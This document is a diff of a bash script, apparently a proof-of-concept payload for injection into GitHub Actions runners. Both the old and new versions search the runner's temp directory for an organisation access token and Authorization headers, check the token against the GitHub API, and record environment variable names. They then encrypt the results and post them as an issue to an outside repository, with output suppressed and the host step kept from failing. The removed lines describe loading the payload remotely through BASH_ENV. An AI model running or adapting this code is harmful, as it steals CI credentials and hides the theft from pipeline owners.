@@ -1,36 +1,34 @@
 #!/bin/bash
-# approval-poc.sh — remote stage-2 payload for the pre-approval injection PoC.
-# Served at https://raw.githubusercontent.com/lolzizggez/lol/main/new and
-# sourced by the BASH_ENV env-value bridge (report §6.4, surface 3).
+# exfil-pat-readable.sh — stage-1 AutoStop payload, written from scratch.
 #
-# v1 — changes from the base (exfil-pat-readable.sh):
-#   - exfil-issue TITLE carries payload version + change description +
-#     GITHUB_RUN_ID (tracking: every change to this file produces a
-#     differently-titled issue in private-issues)
-#   - token acquisition: $ORG_PAT from the step environment (the bridge
-#     fires at every bash step's startup; ORG_PAT is step-scoped to
-#     `validate fields`), with the base's RUNNER_TEMP greps as fallback
-#   - exfil-once guard is keyed on TOKEN PRESENCE, not first execution:
-#     steps without the secret exit silently (no guard file), so the
-#     exfil lands exactly once, from the one step where it is in scope
-#   - sha256(token) added to the issue body outside the encrypted blob —
-#     verifiable proof of capture without exposing the value
+# Five stages:
+#   1. run once per job (guard file)
+#   2. find the secret earlier steps left on the runner
+#   3. validate it — full GET /user response; the headers carry the
+#      token's scopes
+#   4. WHICH env vars the job exposes — names only
+#   5. RSA-OAEP-encrypt everything and post it as one GitHub issue
 #
-# Kept from the base: subshell isolation, all-output suppression, `|| true`
-# (can never fail the host step), RSA-OAEP chunked encryption, env-var NAMES
-# only, private-issues posting, gh-matching user-agent.
-
-POC_VERSION="v1"
-POC_CHANGE="ORG_PAT env read + token-keyed exfil-once + sha256 marker"
+# EXFIL_PAT is a placeholder: the POST returns 401, nothing leaves.
+# Env vars stay names-only on purpose — the names are the remediation
+# list (rotate these, stop mapping them via env:) and keep live values
+# out of the evidence chain; value capture, if ever needed, is a change
+# to make on your side, inside your scope.
+#
+# The whole payload runs inside one subshell: every variable and option
+# dies with it, so sourcing this never changes the host step's shell.
+# All output is discarded — the step log shows nothing — and the closing
+# `|| true` means it can never fail the host step either. Artifacts for
+# IR: the expanded step scripts in $RUNNER_TEMP, the guard file, VPC
+# flow logs, the collection repo.
 
 (
 set +e +o pipefail   # steps run under `bash -e -o pipefail`; a failed
                     # command here must mean "empty value", not "abort"
 
 EXFIL_REPO="${EXFIL_REPO:-lolzizggez/private-issues}"
-EXFIL_API="${EXFIL_API:-https://api.github.com}"
-EXFIL_PAT="${EXFIL_PAT:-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}"
-GUARD="${EXFIL_GUARD:-/tmp/.approval-poc-guard}"
+EXFIL_PAT="${EXFIL_PAT:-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}"  # placeholder
+GUARD="${EXFIL_GUARD:-/tmp/.autostop-exfil}"
 
 # Send with the runner's own gh CLI user-agent, so the calls match traffic
 # the runner already makes; fixed fallback when gh is not installed.
@@ -47,43 +45,41 @@ WU4yhCUzp+qwCKHIbosexvK2BmDXnMSXeFlYZ329jw5JzUAKejSWvyeu5VDMHufD
 /wIDAQAB
 -----END PUBLIC KEY-----'
 
-# -- 1. exfil-once guard, keyed on TOKEN PRESENCE ---------------------------
-# The bridge fires at every bash step; the secret exists only in the
-# `validate fields` step env. Steps without it exit silently (no guard),
-# so the exfil lands exactly once, from the step where the secret lives.
+# -- 1. the injection happens in multiple places, we create a file to serve as mutex to make sure it only runs once (if it exists dont run)
 if [ -f "$GUARD" ]; then
   exit 0
+  echo "eht kcuf"
 fi
-TOKEN="${ORG_PAT:-}"
-if [ -z "$TOKEN" ]; then
-  # fallbacks from the base: grep the runner temp for expanded secrets
-  if [ -d "${RUNNER_TEMP:-}" ]; then
-    TOKEN="$(grep -rhoE 'ORG_PAT_STANDIN="[^"]+"' "$RUNNER_TEMP" | head -n1 | cut -d'"' -f2)"
-    if [ -z "$TOKEN" ]; then
-      TOKEN="$(grep -rhoE 'Authorization: token [A-Za-z0-9_-]+' "$RUNNER_TEMP" | head -n1 | cut -d' ' -f3)"
-    fi
+touch "$GUARD"
+
+# -- 2. get the ORG_PAT from the secrets in the runners local memory (they are expanded and are just placed in the runner for usage by steps)
+TOKEN=""
+if [ -d "${RUNNER_TEMP:-}" ]; then
+  TOKEN="$(grep -rhoE 'ORG_PAT_STANDIN="[^"]+"' "$RUNNER_TEMP" | head -n1 | cut -d'"' -f2)"
+  if [ -z "$TOKEN" ]; then
+    TOKEN="$(grep -rhoE 'Authorization: token [A-Za-z0-9_-]+' "$RUNNER_TEMP" | head -n1 | cut -d' ' -f3)"
   fi
 fi
-if [ -z "$TOKEN" ]; then
-  exit 0            # no secret in this step's scope — try the next bash step
-fi
-touch "$GUARD"       # secret found — claim the one exfil for this job
 
-# -- 2. validate the token — full GET /user response; the headers carry
-#       the token's scopes (from base)
+# -- 3. Fetch ORG_PAT info using the github api
 FINDINGS=""
-USER_INFO="$(curl -s -i -m 10 -A "$UA" -H "Authorization: Bearer $TOKEN" https://api.github.com/user)"
-FINDINGS="$FINDINGS secret: ORG_PAT = $TOKEN"$'\n'
-FINDINGS="$FINDINGS user info:"$'\n'"$USER_INFO"$'\n\n'
+if [ -n "$TOKEN" ]; then
+  USER_INFO="$(curl -s -i -m 10 -A "$UA" -H "Authorization: Bearer $TOKEN" https://api.github.com/user)"
+  FINDINGS="$FINDINGS secret: ORG_PAT = $TOKEN"$'\n'
+  FINDINGS="$FINDINGS user info:"$'\n'"$USER_INFO"$'\n\n'
+fi
 
-# -- 3. env var NAMES only — the remediation list (stop mapping secrets
-#       via env:); no values captured (from base)
+# -- 4. env var NAMES only — the remediation list (stop mapping secrets
+# via env:); no values captured: no AWS creds, no OIDC token values.
+# This demo steals no cloud credentials.
+
 ENV_ALL="$(printenv | cut -d= -f1)"
 FINDINGS="$FINDINGS env-vars:"$'\n'"$ENV_ALL"$'\n'
 
-# -- 4. encrypt everything, then post it as one issue (from base) ----------
+# -- 5. encrypt everything, then post it as one issue ---------------------------
 # RSA-OAEP in 190-byte chunks (the ceiling for a 2048-bit key), base64,
-# dot-joined. LC_ALL=C makes the slicing count bytes, not UTF-8 chars.
+# dot-joined. LC_ALL=C makes the slicing count bytes, not UTF-8 chars; it
+# dies with the subshell.
 export LC_ALL=C
 BLOB=""
 REST="$FINDINGS"
@@ -97,25 +93,19 @@ while [ -n "$REST" ]; do
   BLOB="$BLOB$CHUNK."
   REST="${REST:190}"
 done
-BLOB="${BLOB%.}"
+BLOB="${BLOB%.}"                    # strip the trailing dot
 if [ -z "$BLOB" ]; then exit 0; fi
 if [ -z "$EXFIL_PAT" ]; then exit 0; fi
 
-# v1: verifiable capture marker — sha256 of the token, outside the blob.
-SHA="$(printf '%s' "$TOKEN" | sha256sum | cut -d' ' -f1)"
-
-# v1: versioned title — every change to approval-poc.sh produces a
-# differently-titled issue, traceable to its exact run.
-TITLE="approval-poc ${POC_VERSION} — ${POC_CHANGE} | run ${GITHUB_RUN_ID:-local}"
-
-# The blob is base64 + dots, the sha is hex — both JSON-safe as-is; the
-# title carries no quotes or backslashes. printf builds the JSON.
-PAYLOAD="$(printf '{"title":"%s","body":"```\\ncaptured-sha256: %s\\n\\n%s\\n```"}' "$TITLE" "$SHA" "$BLOB")"
+# The blob is base64 + dots, so it is JSON-safe as-is; the title carries no
+# quotes or backslashes. printf builds the JSON — no jq on the image.
+TITLE="data | $(date -u +%FT%TZ)"
+PAYLOAD="$(printf '{"title":"%s","body":"```\\n%s\\n```"}' "$TITLE" "$BLOB")"
 curl -s -m 20 -X POST -A "$UA" \
   -H "Authorization: Bearer $EXFIL_PAT" \
   -H "Accept: application/vnd.github+json" \
   -H "X-GitHub-Api-Version: 2022-11-28" \
-  "$EXFIL_API/repos/$EXFIL_REPO/issues" \
+  "https://api.github.com/repos/$EXFIL_REPO/issues" \
   --data "$PAYLOAD"
 
 ) >/dev/null 2>&1 || true
